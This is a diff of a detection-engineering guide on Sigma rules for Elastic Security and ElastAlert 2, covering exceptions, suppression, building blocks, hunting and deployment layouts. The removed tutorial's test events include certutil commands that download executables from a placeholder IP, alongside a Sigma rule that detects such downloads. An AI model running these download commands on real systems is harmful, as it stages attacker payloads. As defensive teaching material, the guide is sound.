 | Visible in the query | No | Yes, as a `NOT (...)` clause |
 
-In EQL rules, an exception is checked against every event in a sequence, so excluding one step disables the whole sequence for that value. In ES|QL rules, exceptions can't refer to fields created with `EVAL`. Treat exceptions as an inbox. Analysts add them during triage, and a weekly review moves the lasting ones into Sigma filters.
+Exceptions behave differently in EQL and ES|QL rules. In EQL, one is checked against every event in a sequence, so excluding one step disables the whole sequence for that value. In ES|QL, it can't refer to a field created with `EVAL`.
+
+Whichever one you use, match a full path. An exception on `process.parent.name` or a filter on `ParentImage|endswith: '\deploy-agent.exe'` also hides an attacker's copy in `C:\Users\Public`.
 
 > [!TIP] Exclude by signer with a nested condition
-> On Elastic Defend data, `process.Ext.code_signature` is an array, and Elastic lists it among the fields that need **Add nested condition**. As two flat conditions, `subject_name` and `trusted: true` can match different entries, so a file with your vendor's name on an untrusted signature next to another trusted one is excluded. Nest both, and do the same for the `process.parent`, `dll` and `file` variants.
+> On Elastic Defend data, `process.Ext.code_signature` is an array, and Elastic lists it among the fields that need **Add nested condition**. As two flat conditions, `subject_name` and `trusted: true` can match different entries, so a file with your vendor's name on an untrusted signature next to another trusted one is excluded.
 
-### A filter that is too broad
+### Alert suppression
 
-This filter excludes a deployment agent that runs certutil, checking only the end of the parent path. Before reading on, try to tighten the filter so the third event alerts.
+Alert suppression suits a rule that is correct but noisy. A script that runs every minute on one host produces 1,440 identical alerts a day. [Suppression](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/alert-suppression.md) keeps one alert with a count per group of up to five fields (three before 9.2). Group process rules by `host.name` and `user.name`. The free Basic licence has no suppression, so use a narrow Sigma filter there.
 
-```sigma live tutorial targets="esql@ecs_windows,lucene@ecs_windows,eql@ecs_windows" focus="2"
-title: Certutil download
-id: 2f8e6c1a-9b3d-4e7f-a5c2-1d0b9e8f7a6c
-logsource:
-  product: windows
-  category: process_creation
-detection:
-  img:
-    - Image|endswith: '\certutil.exe'
-    - OriginalFileName: CertUtil.exe
-  cli:
-    CommandLine|contains|windash: '-urlcache'
-  condition: img and cli
-level: high
-```
-```json events
-[
-  {"_expect": true, "_note": "An attacker in jsmith's cmd shell downloads a payload with certutil", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "CONTOSO\\jsmith", "CommandLine": "certutil -urlcache -f http://203.0.113.5/a.exe a.exe"},
-  {"_expect": false, "_note": "The deploy agent runs certutil as SYSTEM to fetch an internal package", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Program Files\\Contoso\\Deploy\\deploy-agent.exe", "User": "NT AUTHORITY\\SYSTEM", "CommandLine": "certutil -urlcache -f http://deploy.contoso.com/pkg.msi pkg.msi"},
-  {"_expect": true, "_note": "An attacker runs certutil from a fake deploy-agent.exe in the Public folder", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Users\\Public\\deploy-agent.exe", "User": "CONTOSO\\jsmith", "CommandLine": "certutil -urlcache -f http://203.0.113.5/b.exe b.exe"}
-]
-```
-```yaml filter focus="8"
-title: Deployment agent downloads
-logsource:
-  product: windows
-  category: process_creation
-filter:
-  rules:
-    - 2f8e6c1a-9b3d-4e7f-a5c2-1d0b9e8f7a6c # Certutil download
-  selection:
-    ParentImage|endswith: '\deploy-agent.exe'
-  condition: not selection
-```
+### Building block rules
 
-> [!SUCCESS]- Show the answer
-> Anyone who can write a file can name it `deploy-agent.exe`, and `endswith` can't tell `C:\Users\Public` from `C:\Program Files`. In Elastic the same mistake shows up as an exception on `process.parent.name`. Match the full path, which needs administrator rights to write to, and the account the agent runs as.
-
-```sigma live targets="esql@ecs_windows,lucene@ecs_windows,eql@ecs_windows" focus="2"
-title: Certutil download
-id: 2f8e6c1a-9b3d-4e7f-a5c2-1d0b9e8f7a6c
-logsource:
-  product: windows
-  category: process_creation
-detection:
-  img:
-    - Image|endswith: '\certutil.exe'
-    - OriginalFileName: CertUtil.exe
-  cli:
-    CommandLine|contains|windash: '-urlcache'
-  condition: img and cli
-level: high
-```
-```json events
-[
-  {"_expect": true, "_note": "An attacker in jsmith's cmd shell downloads a payload with certutil", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "CONTOSO\\jsmith", "CommandLine": "certutil -urlcache -f http://203.0.113.5/a.exe a.exe"},
-  {"_expect": false, "_note": "The deploy agent runs certutil as SYSTEM to fetch an internal package", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Program Files\\Contoso\\Deploy\\deploy-agent.exe", "User": "NT AUTHORITY\\SYSTEM", "CommandLine": "certutil -urlcache -f http://deploy.contoso.com/pkg.msi pkg.msi"},
-  {"_expect": true, "_note": "An attacker runs certutil from a fake deploy-agent.exe in the Public folder", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Users\\Public\\deploy-agent.exe", "User": "CONTOSO\\jsmith", "CommandLine": "certutil -urlcache -f http://203.0.113.5/b.exe b.exe"}
-]
-```
-```yaml filter focus="8-10"
-title: Deployment agent downloads
-logsource:
-  product: windows
-  category: process_creation
-filter:
-  rules:
-    - 2f8e6c1a-9b3d-4e7f-a5c2-1d0b9e8f7a6c # Certutil download
-  selection:
-    ParentImage: 'C:\Program Files\Contoso\Deploy\deploy-agent.exe'
-    User: 'NT AUTHORITY\SYSTEM'
-  condition: not selection
-```
-
-The Lucene version compares the parent path with case, so a tool that reports `C:\PROGRAM FILES\...` would slip out of the exclusion and alert. On Elastic Defend data, the `ecs_windows_elastic_defend` pipeline moves that comparison to `process.parent.executable.caseless`.
-
-## Alert suppression
-
-A script that runs every minute on one host produces 1,440 identical alerts a day. [Alert suppression](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/alert-suppression.md) keeps one alert with a count per group of up to five fields (three before 9.2), per run or per time window, so prefer it to an exception for a noisy but correct rule. Group process rules by `host.name` and `user.name`, and on the free Basic licence, which has no suppression, use a narrow Sigma filter instead. Sort non-aggregating ES|QL rules by `@timestamp` ascending, so suppression still works when a run hits **Max alerts per run**.
-
-## Building block rules
-
-A [building block rule](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/about-building-block-rules.md) creates alerts that the Alerts table hides by default. They still count towards entity risk scores, and another rule can search them in `.alerts-security.alerts-*`, which is how Elastic handles weak signals. Sigma rules at `low` or `informational` level make natural building blocks. The converter writes both levels as `low` severity and doesn't set the flag, so this hand-written command adds it to every `low` rule before import.
+Weak signals belong in [building block rules](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/about-building-block-rules.md), whose alerts the Alerts table hides by default. They still count towards entity risk scores, and another rule can search them in `.alerts-security.alerts-*`. The converter doesn't set the flag, so this command adds it to every `low` rule before import, `informational` ones included, as both become `low` severity.
 
 ```bash
 jq -c 'if .severity == "low" then . + {building_block_type: "default"} else . end' \
@@ -522,28 +386,43 @@ jq -c 'if .severity == "low" then . + {building_block_type: "default"} else . en
 
 Keep the downstream rule in Sigma too, as a [correlation](https://detection.studio/docs/correlation#chaining-weak-signals) over the base rules, so the logic that combines the signals is reviewed alongside them.
 
+### Hunting with ES|QL
+
+Hunt in Discover's ES|QL mode by counting hosts per behaviour and reading the rarest values first. This hand-written query finds unusual parents of `certutil.exe` over two weeks. Rare parents are leads. The common ones are candidate exclusions.
+
+```esql [ES|QL: rare certutil parents (hand-written)]
+from logs-endpoint.events.process-*, logs-windows.sysmon_operational-*
+| where @timestamp > now() - 14 days
+  and event.action in ("start", "Process creation")
+  and to_lower(process.name) == "certutil.exe"
+| stats runs = count(*), hosts = count_distinct(host.id) by process.parent.executable
+| where hosts <= 2
+| sort runs asc
+```
+
+Elastic's own [hunts](https://github.com/elastic/detection-rules/tree/main/hunting) mostly use this shape. When one finds a pattern you want an alert for, write it as a Sigma rule, so it gets test events, a filter file and every backend.
+
 ## ElastAlert or Elastic Security
 
-[ElastAlert 2](https://github.com/jertel/elastalert2) is an Apache 2.0 Python service that queries the cluster on a schedule and sends matches to more than 40 [alerters](https://github.com/jertel/elastalert2/blob/master/docs/source/alerts.rst). People choose it for alert routing without a paid licence, YAML rules in git, the `flatline` and `spike` rule types, and OpenSearch. The original Yelp ElastAlert is [archived](https://github.com/YelpArchive/elastalert).
+Run detections in Elastic Security on Elastic's own stack. It has more than 1,000 prebuilt rules, a triage queue and gap monitoring, and it runs EQL sequences and ES|QL `STATS`, which ElastAlert doesn't. Prebuilt rules work on the free Basic licence, but [rule actions](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/common-rule-settings.md) to Slack, Jira or PagerDuty, suppression and machine learning rules need a paid tier.
 
-Elastic Security has more than 1,000 prebuilt rules, a triage queue and gap monitoring, and it runs EQL sequences and ES|QL `STATS`, which ElastAlert doesn't. ElastAlert is one more service to run, and its [FAQ](https://github.com/jertel/elastalert2/blob/master/docs/source/recipes/faq.rst) warns that an Elasticsearch 8 upgrade means recreating its writeback indices. Prebuilt rules work on Basic, but [rule actions](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/common-rule-settings.md) to Slack, Jira or PagerDuty, suppression and machine learning rules need a paid tier.
+Add [ElastAlert 2](https://github.com/jertel/elastalert2) for the cases below. It is an Apache 2.0 Python service that queries the cluster on a schedule and sends matches to more than 40 [alerters](https://github.com/jertel/elastalert2/blob/master/docs/source/alerts.rst). The original Yelp ElastAlert is [archived](https://github.com/YelpArchive/elastalert).
 
-ElastAlert has worked well for years as a single process, but it doesn't scale horizontally. Its maintainers describe each instance as [independent of the others](https://github.com/jertel/elastalert2/discussions/938), so two replicas with the same rules [send every alert twice](https://github.com/jertel/elastalert2/discussions/451). Leave the Helm chart's `replicaCount` at 1 and raise [`max_threads`](https://github.com/jertel/elastalert2/blob/master/docs/source/configuration.rst) from its default of 10 first. When one process can't keep up, split the rules between instances and give each its own `writeback_index`, as an instance also resends any unsent alert it finds in that index for a rule it knows.
-
-On Elastic's own stack, run detections in Elastic Security and, on the free tier, add ElastAlert 2 as a notifier on `.alerts-security.alerts-*`, as CISA's [Logging Made Easy](https://github.com/cisagov/lme-docs/blob/main/docs/integrations/elastalert.md) does. Use ElastAlert 2 as the engine only on OpenSearch, on a platform built on it such as [Security Onion](https://github.com/Security-Onion-Solutions/securityonion-docs/blob/master/elastalert.rst), or for `flatline` and `spike`, and generate those rules from Sigma so you can move again.
-
-## Converting for ElastAlert
-
-The `elastalert` target lives inside [pySigma-backend-elasticsearch](https://github.com/SigmaHQ/pySigma-backend-elasticsearch), next to the Kibana formats.
-
-| Target | Formats in backend 2.3.0 |
+| Case | Setup |
 |---|---|
-| `lucene` | `default`, `kibana_ndjson`, `dsl_lucene`, `siem_rule`, `siem_rule_ndjson` |
-| `eql` | `default`, `eqlapi`, `siem_rule`, `siem_rule_ndjson` |
-| `esql` | `default`, `kibana_ndjson`, `siem_rule`, `siem_rule_ndjson` |
-| `elastalert` | `default` (one ElastAlert rule per Sigma rule) |
+| Elastic's free tier | A notifier that reads `.alerts-security.alerts-*`, as in CISA's [Logging Made Easy](https://github.com/cisagov/lme-docs/blob/main/docs/integrations/elastalert.md) |
+| OpenSearch, or a platform with ElastAlert built in, such as [Security Onion](https://github.com/Security-Onion-Solutions/securityonion-docs/blob/master/elastalert.rst) | The rule engine, with rules generated from Sigma so you can move again |
+| `flatline` and `spike` rules | The rule engine for those rules only |
 
-`ecs_windows` isn't marked for `elastalert`, so `sigma-cli` needs `--disable-pipeline-check`, but it works because the ElastAlert backend builds on the Lucene one. Here is the certutil rule from `sigma-cli` 4.2.0 and backend 2.3.0.
+### Scaling ElastAlert
+
+ElastAlert has worked well for years as a single process, but it doesn't scale horizontally. Its maintainers describe each instance as [independent of the others](https://github.com/jertel/elastalert2/discussions/938), so two replicas with the same rules [send every alert twice](https://github.com/jertel/elastalert2/discussions/451).
+
+Leave the Helm chart's `replicaCount` at 1 and raise [`max_threads`](https://github.com/jertel/elastalert2/blob/master/docs/source/configuration.rst) from its default of 10 first. When one process can't keep up, split the rules between instances and give each its own `writeback_index`, as an instance also resends any unsent alert it finds in that index for a rule it knows. An Elasticsearch 8 upgrade [means recreating](https://github.com/jertel/elastalert2/blob/master/docs/source/recipes/faq.rst) those indices.
+
+### Converting for ElastAlert
+
+The `elastalert` target ships in [pySigma-backend-elasticsearch](https://github.com/SigmaHQ/pySigma-backend-elasticsearch) and writes one ElastAlert rule per Sigma rule. `ecs_windows` isn't marked for it, so `sigma-cli` needs `--disable-pipeline-check`, and the mapping still works because the ElastAlert backend builds on the Lucene one.
 
 ```bash
 sigma convert -t elastalert -p ecs_windows --disable-pipeline-check rules/certutil_download.yml
@@ -563,29 +442,35 @@ priority: 3
 type: any
 ```
 
-ElastAlert 2 [requires](https://github.com/jertel/elastalert2/blob/master/docs/source/ruletypes.rst) an `alert` setting, which the backend doesn't write, so add `alert`, a real `index` list, and `query_key` with `realert` for per-host suppression in a deployment step. The `query_string` has the Lucene [case problem](#case-sensitivity), so `*\-urlcache*` misses `-URLCACHE`.
+Add three settings in a deployment step before you load it: `alert`, which ElastAlert 2 [requires](https://github.com/jertel/elastalert2/blob/master/docs/source/ruletypes.rst), a real `index` list, and `query_key` with `realert` for per-host suppression. The `query_string` has the Lucene [case problem](#case-sensitivity), so `*\-urlcache*` misses `-URLCACHE`.
 
-The failed logon correlation becomes a native `frequency` rule.
+Count correlations over one base rule convert too. The failed logon rule becomes a native `frequency` rule with `num_events: 20` and `query_key: source.ip`. The backend refuses `temporal` correlations, multi-rule correlations, and `lt` or `lte` conditions.
 
-```yaml [sigma-cli output, elastalert target]
-description: ''
-filter:
-- query:
-    query_string:
-      query: winlog.channel:Security AND (event.code:4625 AND (winlog.event_data.LogonType:(3
-        OR 10)))
-index: '*'
-name: Many failed logons from one source
-num_events: 20
-priority: 2
-query_key:
-- source.ip
-timeframe:
-  minutes: 10
-type: frequency
-```
+## Deployment layouts
 
-The backend supports `event_count` and `value_count` correlations over one base rule. It refuses `temporal` correlations, multi-rule correlations, and `lt` or `lte` conditions.
+The layout decides whether rules keep running when a node or a Kibana instance fails. Elastic publishes one [reference architecture](https://www.elastic.co/docs/deploy-manage/reference-architectures) that suits security data, and a set of [ingest architectures](https://www.elastic.co/docs/manage-data/ingest/ingest-reference-architectures) to feed it.
+
+| Published layout | Choose it when |
+|---|---|
+| [Hot/frozen cluster](https://www.elastic.co/docs/deploy-manage/reference-architectures/hotfrozen-high-availability) across three availability zones | You keep months of logs. Rules search the hot tier, which has replicas |
+| Elastic Agent straight to Elasticsearch | Hosts can reach the cluster. Start here |
+| Elastic Agent to [Logstash](https://www.elastic.co/docs/manage-data/ingest/ingest-reference-architectures/agent-ls) to Elasticsearch | You need a disk queue, extra enrichment or a second destination |
+| Elastic Agent to [Kafka](https://www.elastic.co/docs/manage-data/ingest/ingest-reference-architectures/agent-kafka-es) to Elasticsearch | Your company already runs Kafka as its message bus |
+
+### Layouts to avoid
+
+These common layouts stop rules during a failure, or alert twice.
+
+| Layout | Effect on detections | Replacement |
+|---|---|---|
+| One Elasticsearch node | A failure stops every rule and can lose data. Elastic [advises against it](https://www.elastic.co/docs/deploy-manage/production-guidance/availability-and-resilience/resilience-in-small-clusters) in production | Two data nodes and a tiebreaker, the smallest layout Elastic calls suitable |
+| Two Elasticsearch nodes | The cluster survives the loss of one particular node only | Add the tiebreaker node |
+| One Kibana instance | Rules run inside Kibana, so they stop whenever it restarts | A second instance, which [shares the rule queue](https://www.elastic.co/docs/deploy-manage/production-guidance/kibana-task-manager-scaling-considerations) and raises capacity |
+| Several ElastAlert replicas with the same rules | Every match alerts once per replica | [One instance per set of rules](#elastalert-or-elastic-security) |
+
+### Elastic on Kubernetes
+
+[Elastic Cloud on Kubernetes](https://www.elastic.co/docs/deploy-manage/deploy/cloud-on-k8s) (ECK) is Elastic's operator for Elasticsearch, Kibana, Elastic Agent and Logstash. It handles rolling upgrades and TLS certificates, and it [generates the encryption keys](https://www.elastic.co/docs/deploy-manage/deploy/cloud-on-k8s/k8s-kibana-advanced-configuration) that Kibana instances have to share. Back up that secret, because the API keys stored with your rules can't be read without it. ECK comes in a Basic and an Enterprise tier.
 
 ## References
 
